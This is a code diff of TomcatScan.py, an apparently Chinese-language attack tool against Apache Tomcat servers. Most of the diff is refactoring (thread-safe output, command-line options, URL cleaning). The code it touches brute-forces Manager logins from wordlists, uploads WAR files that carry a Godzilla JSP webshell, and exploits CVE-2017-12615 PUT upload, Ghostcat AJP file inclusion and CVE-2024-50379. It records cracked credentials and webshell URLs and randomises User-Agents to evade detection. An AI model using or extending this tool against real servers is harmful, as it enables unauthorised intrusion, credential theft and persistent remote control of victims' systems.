@@ -4,16 +4,19 @@
 # @File    : TomcatScan.py
 # @Project : TomcatScan
 
+import argparse
 import logging
 import os
 import random
 import re
 import string
+import sys
+import threading
 import time
 import zipfile
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from urllib.parse import urlparse
-from pocs.CVE_2024_50379 import check_cve_2024_50739
+
 import requests
 import urllib3
 import yaml
@@ -23,6 +26,7 @@ from requests.auth import HTTPBasicAuth
 
 from common.common import getRandomUserAgent
 from model.Tomcat import Tomcat
+from pocs.cve_2024_50379 import check_cve_2024_50379
 
 # 忽略HTTPS请求中的不安全请求警告
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
@@ -30,6 +34,9 @@ urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 # 配置日志格式，输出INFO级别及以上的日志消息
 logging.basicConfig(level=logging.INFO, format='%(message)s')
 logger = logging.getLogger()
+
+# 多线程写结果文件时使用的互斥锁
+_OUTPUT_LOCK = threading.Lock()
 
 
 # 加载配置文件
@@ -51,6 +58,7 @@ def load_config(config_file):
 def load_file(file_path):
     """
     读取指定文件内容并返回一个包含每行内容的列表。
+    自动跳过空行和以 # 开头的注释行。
 
     参数:
         file_path (str): 文件路径
@@ -61,14 +69,15 @@ def load_file(file_path):
     if not os.path.isfile(file_path):
         logger.error(f"文件 {file_path} 不存在")
         return []
-    with open(file_path, 'r', encoding='utf-8') as file:
-        return [line.strip() for line in file.readlines()]
+    with open(file_path, 'r', encoding='utf-8-sig') as file:
+        return [line.strip() for line in file if line.strip() and not line.strip().startswith('#')]
 
 
 # 清理URL以确保路径正确
 def clean_url(url):
     """
-    清理URL以确保路径正确。
+    清理URL：去除首尾空白与末尾斜杠，并移除末尾的 /manager/html 后缀。
+    注意：不能使用 str.rstrip('/manager/html')，它按字符集合裁剪会误伤路径。
 
     参数:
         url (str): 原始URL
@@ -76,7 +85,46 @@ def clean_url(url):
     返回:
         str: 清理后的URL
     """
-    return url.rstrip('/manager/html')
+    cleaned = (url or "").strip().rstrip('/')
+    suffix = '/manager/html'
+    if cleaned.endswith(suffix):
+        cleaned = cleaned[:-len(suffix)].rstrip('/')
+    return cleaned
+
+
+# 读取 shell 载荷内容：优先读取外置文件，兼容旧的内嵌配置
+def get_shell_content(config):
+    """
+    获取 JSP shell 载荷内容。
+
+    参数:
+        config (dict): 配置字典
+
+    返回:
+        str: shell 载荷内容
+    """
+    files_cfg = config.get('files', {})
+    shell_file = files_cfg.get('shell_file')
+    if shell_file and os.path.isfile(shell_file):
+        with open(shell_file, 'r', encoding='utf-8') as f:
+            return f.read()
+    if shell_file:
+        logger.warning(f"{Fore.YELLOW}[!] shell 文件 {shell_file} 不存在，尝试使用内嵌内容{Style.RESET_ALL}")
+    return files_cfg.get('shell_file_content') or ''
+
+
+# 追加写入结果文件，保证多线程下写入安全
+def append_output(output_file, line):
+    """
+    线程安全地向结果文件追加一行内容。
+
+    参数:
+        output_file (str): 输出文件路径
+        line (str): 待写入的一行内容
+    """
+    with _OUTPUT_LOCK:
+        with open(output_file, 'a', encoding='utf-8') as f:
+            f.write(line if line.endswith('\n') else line + '\n')
 
 
 # 生成随机的6位数字字母组合，用于WAR包和JSP文件名
@@ -96,7 +144,7 @@ def generate_random_string(length=6):
 # 生成 WAR 文件，其中包含 Godzilla Webshell
 def generate_war(config):
     """
-    生成包含Godzilla Webshell的WAR文件，并创建临时JSP文件。
+    生成包含 Webshell 的 WAR 文件，并清理临时 JSP 文件。
 
     参数:
         config (dict): 配置字典，包含shell内容
@@ -104,7 +152,7 @@ def generate_war(config):
     返回:
         tuple: 包含WAR文件名、随机字符串和JSP文件名的元组
     """
-    shell_content = config['files'].get('shell_file_content', '<%-- 默认的 shell.jsp 内容 --%>')
+    shell_content = get_shell_content(config) or '<%-- 默认的 shell.jsp 内容 --%>'
     random_string = generate_random_string()
     war_file_name = f"{random_string}.war"
     shell_file_name = f"{generate_random_string()}.jsp"
@@ -118,13 +166,17 @@ def generate_war(config):
         with zipfile.ZipFile(war_file_name, 'w', zipfile.ZIP_DEFLATED) as war:
             war.write(shell_file_name, shell_file_name)
 
-        # 删除临时 JSP 文件
-        os.remove(shell_file_name)
-
         return war_file_name, random_string, shell_file_name
-    except Exception as e:
+    except OSError as e:
         logger.error(f"[-] WAR 包生成失败: {str(e)}")
         return None, None, None
+    finally:
+        # 无论成功与否都清理临时 JSP 文件
+        if os.path.isfile(shell_file_name):
+            try:
+                os.remove(shell_file_name)
+            except OSError as e:
+                logger.error(f"[-] 删除临时 JSP 文件失败: {str(e)}")
 
 
 # 获取登录后的JSESSIONID和CSRF_NONCE，用于进一步的WAR文件上传
@@ -154,8 +206,15 @@ def get_jsessionid_and_csrf_nonce(url, username, password):
         soup = BeautifulSoup(response.text, 'html.parser')
 
         # 提取 CSRF_NONCE 值
+        csrf_nonce = None
         csrf_nonce_match = re.search(r'org\.apache\.catalina\.filters\.CSRF_NONCE=([A-F0-9]+)', response.text)
-        csrf_nonce = csrf_nonce_match.group(1) if csrf_nonce_match else None
+        if csrf_nonce_match:
+            csrf_nonce = csrf_nonce_match.group(1)
+        else:
+            # 兼容隐藏在表单 input 中的 CSRF_NONCE
+            nonce_input = soup.find('input', {'name': 'org.apache.catalina.filters.CSRF_NONCE'})
+            if nonce_input and nonce_input.get('value'):
+                csrf_nonce = nonce_input['value']
 
         # 提取文件上传字段名
         file_input = soup.find('input', {'type': 'file'})
@@ -205,7 +264,8 @@ def deploy_godzilla_war(url, username, password, war_file_path, random_string, s
     while attempt < max_retries:
         try:
             # 使用获取到的 JSESSIONID 和 CSRF_NONCE 进行上传
-            deploy_url = f"{url}/manager/html/upload?org.apache.catalina.filters.CSRF_NONCE={csrf_nonce}"
+            csrf_query = f"?org.apache.catalina.filters.CSRF_NONCE={csrf_nonce}" if csrf_nonce else ""
+            deploy_url = f"{url}/manager/html/upload{csrf_query}"
             cookies = {'JSESSIONID': jsessionid}
 
             # 打开 WAR 文件进行二进制读取
@@ -225,8 +285,7 @@ def deploy_godzilla_war(url, username, password, war_file_path, random_string, s
             if shell_response.status_code == 200:
                 # 如果成功获取Webshell，记录相关信息
                 logger.info(f"{Fore.RED}[+] 成功获取 Webshell: {shell_url}{Style.RESET_ALL}")
-                with open(output_file, 'a', encoding='utf-8') as f:
-                    f.write(f"{url} {username}:{password} - Webshell: {shell_url}\n")
+                append_output(output_file, f"{url} {username}:{password} - Webshell: {shell_url}")
             else:
                 # 如果获取Webshell失败，发出警告
                 logger.warning(f"{Fore.YELLOW}[!] 获取 Webshell 失败: {shell_url} {Style.RESET_ALL}")
@@ -266,12 +325,12 @@ def check_weak_password(url, usernames, passwords, output_file, max_retries, ret
         tuple: 包含成功登录的URL、用户名和密码的元组
     """
     # 移除URL末尾的斜杠，确保URL格式一致性
-    base_url = url.rstrip('/')
+    base_url = clean_url(url)
     # 检查URL是否包含特定路径，如果没有则添加
     if not base_url.endswith('/manager/html'):
         url_with_path = f"{base_url}/manager/html"
     else:
-        url_with_path = url
+        url_with_path = base_url
 
     # 随机选择一个User-Agent，以避免因请求模式一致而被服务器识别为自动化请求
     headers = {
@@ -296,8 +355,7 @@ def check_weak_password(url, usernames, passwords, output_file, max_retries, ret
                         success_entry = f"{url_with_path} {username}:{password}"
                         logger.info(f"{Fore.RED}[+] 登录成功 {success_entry}{Style.RESET_ALL}")
                         # 将成功登录的信息写入输出文件
-                        with open(output_file, 'a', encoding='utf-8') as f:
-                            f.write(success_entry + "\n")
+                        append_output(output_file, success_entry)
 
                         # 登录成功后生成WAR文件
                         war_file_name, random_string, shell_file_name = generate_war(config)
@@ -325,7 +383,7 @@ def check_weak_password(url, usernames, passwords, output_file, max_retries, ret
             # 增加重试次数
             attempt += 1
     # 如果达到最大重试次数，记录错误信息并返回None
-    if attempt == max_retries:
+    if attempt >= max_retries:
         logger.error(
             f"{Fore.CYAN}[*] 最大重试次数已达，无法访问 {url_with_path}，将该 URL 从检测列表中移除 {Style.RESET_ALL}")
         return None  # 返回 None 表示该 URL 无法访问
@@ -371,20 +429,30 @@ def validate_config(config):
     返回:
         bool: 配置是否有效
     """
+    if not isinstance(config, dict):
+        logger.error("配置文件内容为空或格式错误")
+        return False
+
     required_fields = {
-        'files': ['url_file', 'user_file', 'passwd_file', 'output_file', 'shell_file_content'],
+        'files': ['url_file', 'user_file', 'passwd_file', 'output_file'],
         'retry': ['check_weak_password', 'deploy_godzilla_war'],
         'thread_pool': ['max_workers_limit', 'min_workers', 'combination_per_thread']
     }
 
     for section, fields in required_fields.items():
-        if section not in config:
+        if section not in config or not isinstance(config[section], dict):
             logger.error(f"配置文件中缺少 {section} 部分")
             return False
         for field in fields:
             if field not in config[section]:
                 logger.error(f"配置文件中 {section} 部分缺少 {field} 字段")
                 return False
+
+    # shell 载荷必须至少通过 shell_file 或 shell_file_content 之一提供
+    files_cfg = config['files']
+    if 'shell_file' not in files_cfg and 'shell_file_content' not in files_cfg:
+        logger.error("配置文件中 files 部分缺少 shell_file 或 shell_file_content 字段")
+        return False
 
     return True
 
@@ -406,7 +474,7 @@ def check_cve_2017_12615_and_cnvd_2020_10487(url, config):
     try:
         # 生成随机JSP文件名和shell内容
         jsp_file_name = f"{generate_random_string()}.jsp"
-        shell_file_content = config['files'].get('shell_file_content', '<%-- 默认的 shell 内容 --%>')
+        shell_file_content = get_shell_content(config) or '<%-- 默认的 shell 内容 --%>'
 
         headers = {
             "User-Agent": getRandomUserAgent(),
@@ -442,6 +510,7 @@ def check_cve_2017_12615_and_cnvd_2020_10487(url, config):
                     f"{Fore.GREEN}[-] 失败: CVE-2017-12615 漏洞利用方式{idx + 1} {Fore.WHITE}({response.status_code}) {Fore.BLUE}{method_url} {Style.RESET_ALL}")
 
         # 2. 检测漏洞 (AJP协议漏洞本地文件包含)
+        tomcat_conn = None
         try:
             # 解析 URL 并提取主机名
             parsed_url = urlparse(url)
@@ -452,36 +521,38 @@ def check_cve_2017_12615_and_cnvd_2020_10487(url, config):
             file_path = config['cnvd_2020_10487']['file_path']
             lfi_check = config['cnvd_2020_10487']['lfi_check']
 
-            # 初始化Tomcat AJP连接
-            t = Tomcat.Tomcat(target_host, target_port)
+            # 初始化Tomcat AJP连接（带超时）
+            tomcat_conn = Tomcat.Tomcat(target_host, target_port, timeout=5)
 
             # 发送请求，尝试进行LFI (本地文件包含)
-            _, data = t.perform_request('/asdf', attributes=[
+            _, data = tomcat_conn.perform_request('/asdf', attributes=[
                 {'name': 'req_attribute', 'value': ['javax.servlet.include.request_uri', '/']},
                 {'name': 'req_attribute', 'value': ['javax.servlet.include.path_info', file_path]},
                 {'name': 'req_attribute', 'value': ['javax.servlet.include.servlet_path', '/']}
             ])
 
             if data:
-                # 将接收到的数据解码为字符串
-                result_data = "".join([d.data.decode('utf-8') for d in data])
+                # 将接收到的数据解码为字符串，容错处理非 UTF-8 字节
+                result_data = "".join([d.data.decode('utf-8', errors='replace') for d in data])
                 # 检查返回的数据中是否包含指定的判断条件
                 if lfi_check in result_data:
                     # 如果包含，说明成功进行了本地文件包含
                     logger.info(
                         f"{Fore.RED}[+] CVE-2020-1938/CNVD-2020-10487 本地文件包含成功: {target_host}:{target_port} {Style.RESET_ALL}")
                     # 返回漏洞类型和URL
-                    return True, "CVE-2020-1938/CNVD-2020-10487", f"ajp://{target_host}:{target_port}/WEB-INF/web.xml"
+                    return True, "CVE-2020-1938/CNVD-2020-10487", f"ajp://{target_host}:{target_port}/{file_path}"
         except Exception as e:
             # 如果发生异常，记录失败信息
             logger.warning(
                 f"{Fore.GREEN}[-] 失败: CVE-2020-1938/CNVD-2020-10487 {Fore.BLUE}{url} {Fore.YELLOW}{str(e)} {Style.RESET_ALL}")
+        finally:
+            if tomcat_conn is not None:
+                tomcat_conn.close()
 
         return False, None, None  # 如果两个漏洞都未被利用成功，返回默认的失败值
 
     except requests.exceptions.RequestException as e:
-        logger.warning(
-            f"{Fore.YELLOW}{str(e)} ")
+        logger.warning(f"{Fore.YELLOW}{str(e)} ")
         return False, None, None
 
 
@@ -499,21 +570,18 @@ def detect_and_check(url, usernames, passwords, output_file, config, proxies):
     - proxies: 代理设置，格式为 {'http': 'http://10.10.1.10:3128', 'https': 'http://10.10.1.10:1080'}
     """
 
-    #  检测特定CVE和CNVD漏洞
-
+    # 检测特定CVE和CNVD漏洞
     # 如果漏洞利用成功，则将结果追加到输出文件
     success, vuln_type, exploit_url = check_cve_2017_12615_and_cnvd_2020_10487(url, config)
     if success:
         target_host = url.split("://")[-1].split("/")[0]
-        with open(output_file, 'a', encoding='utf-8') as f:
-            f.write(f"{target_host} - {vuln_type} Exploited: {exploit_url}\n")
-    # 添加新的漏洞 poc
-    # 检测新的CVE-2021-12345漏洞
-    success, vuln_type, exploit_url = check_cve_2024_50739(url, config)
+        append_output(output_file, f"{target_host} - {vuln_type} Exploited: {exploit_url}")
+
+    # 检测 CVE-2024-50379 条件竞争漏洞
+    success, vuln_type, exploit_url = check_cve_2024_50379(url, config)
     if success:
         target_host = url.split("://")[-1].split("/")[0]
-        with open(output_file, 'a', encoding='utf-8') as f:
-            f.write(f"{target_host} - {vuln_type} Exploited: {exploit_url}\n")
+        append_output(output_file, f"{target_host} - {vuln_type} Exploited: {exploit_url}")
 
     # 无论漏洞利用成功与否，都进行弱口令检测
     logger.info(f"{Fore.GREEN}[+] 接下来进行弱口令检测.........")
@@ -524,41 +592,97 @@ def detect_and_check(url, usernames, passwords, output_file, config, proxies):
                         proxies)
 
 
+def parse_args(argv=None):
+    """
+    解析命令行参数。
+
+    参数:
+        argv (list, optional): 参数列表
+
+    返回:
+        argparse.Namespace: 解析结果
+    """
+    parser = argparse.ArgumentParser(description="Tomcat 漏洞检测工具")
+    parser.add_argument("-c", "--config", default="config.yaml", help="配置文件路径，默认 config.yaml")
+    group = parser.add_mutually_exclusive_group()
+    group.add_argument("--proxy", action="store_true", help="使用配置文件中的代理")
+    group.add_argument("--no-proxy", action="store_true", help="禁用代理")
+    return parser.parse_args(argv)
+
+
+def resolve_proxy(args, config):
+    """
+    决定是否使用代理：优先使用命令行参数，无参数时在交互终端中询问。
+
+    参数:
+        args (argparse.Namespace): 命令行参数
+        config (dict): 配置字典
+
+    返回:
+        tuple: (proxies 配置或 None, 是否继续执行)
+    """
+    use_proxy = None
+    if args.proxy:
+        use_proxy = True
+    elif args.no_proxy:
+        use_proxy = False
+    elif sys.stdin.isatty():
+        while use_proxy is None:
+            use_proxy_input = input("是否使用代理？(Y/N): ").strip().upper()
+            if use_proxy_input in ['Y', 'N']:
+                use_proxy = use_proxy_input == 'Y'
+            else:
+                logger.warning(f"{Fore.RED}输入无效，请输入 Y 或 N。")
+    else:
+        # 非交互环境默认不使用代理，避免阻塞
+        use_proxy = False
+
+    if not use_proxy:
+        logger.info(f"{Fore.RED}[-] 不使用代理")
+        return None, True
+
+    proxies = config.get('proxies') or {}
+    if not proxies:
+        logger.error("配置文件中未配置 proxies 代理设置。")
+        return None, False
+    logger.info(f"{Fore.GREEN}[+] 使用代理: {proxies}")
+    return proxies, True
+
+
 # 主函数
-def main():
+def main(argv=None):
     """
     主函数，负责加载配置、初始化资源并启动漏洞检测流程。
     """
+    args = parse_args(argv)
+
     # 加载配置文件
-    config = load_config("config.yaml")
+    try:
+        config = load_config(args.config)
+    except (OSError, yaml.YAMLError) as e:
+        logger.error(f"加载配置文件失败 {args.config}: {e}")
+        return
 
     # 验证配置文件
     if not validate_config(config):
         return
 
-    # 提示用户是否使用代理
-    while True:
-        use_proxy_input = input("是否使用代理？(Y/N): ").strip().upper()
-        if use_proxy_input in ['Y', 'N']:
-            break
-        else:
-            logger.warning(f"{Fore.RED}输入无效，请输入 Y 或 N。")
-
-    if use_proxy_input == 'Y':
-        proxies = config.get('proxies', None)
-        if not proxies:
-            logger.error("配置文件中未找到代理设置。")
-            return
-        logger.info(f"{Fore.GREEN}[+] 使用代理: {proxies}")
-    else:
-        proxies = None
-        logger.info(f"{Fore.RED}[-] 不使用代理")
+    # 决定代理配置
+    proxies, should_continue = resolve_proxy(args, config)
+    if not should_continue:
+        return
 
     # 加载 URL、用户名和密码文件
     urls = load_file(config['files']['url_file'])
     usernames = load_file(config['files']['user_file'])
     passwords = load_file(config['files']['passwd_file'])
     output_file = config['files']['output_file']
+
+    if not urls:
+        logger.error("URL 列表为空，停止检测。")
+        return
+    if not usernames or not passwords:
+        logger.warning(f"{Fore.YELLOW}[!] 用户名或密码字典为空，将跳过弱口令检测{Style.RESET_ALL}")
 
     # 获取线程池配置
     max_workers_limit = config['thread_pool']['max_workers_limit']
@@ -570,6 +694,8 @@ def main():
 
     # 根据组合总数调整线程池大小
     workers = adjust_thread_pool_size(combination_count, max_workers_limit, min_workers, combination_per_thread)
+    # 实际并发不需要超过 URL 数量
+    workers = max(1, min(workers, len(urls)))
 
     # 使用线程池执行检测任务
     with ThreadPoolExecutor(max_workers=workers) as executor:
@@ -579,7 +705,7 @@ def main():
 
         # 等待所有任务完成
         for future in as_completed(futures):
-            result = future.result()
+            future.result()
 
 
 if __name__ == "__main__":
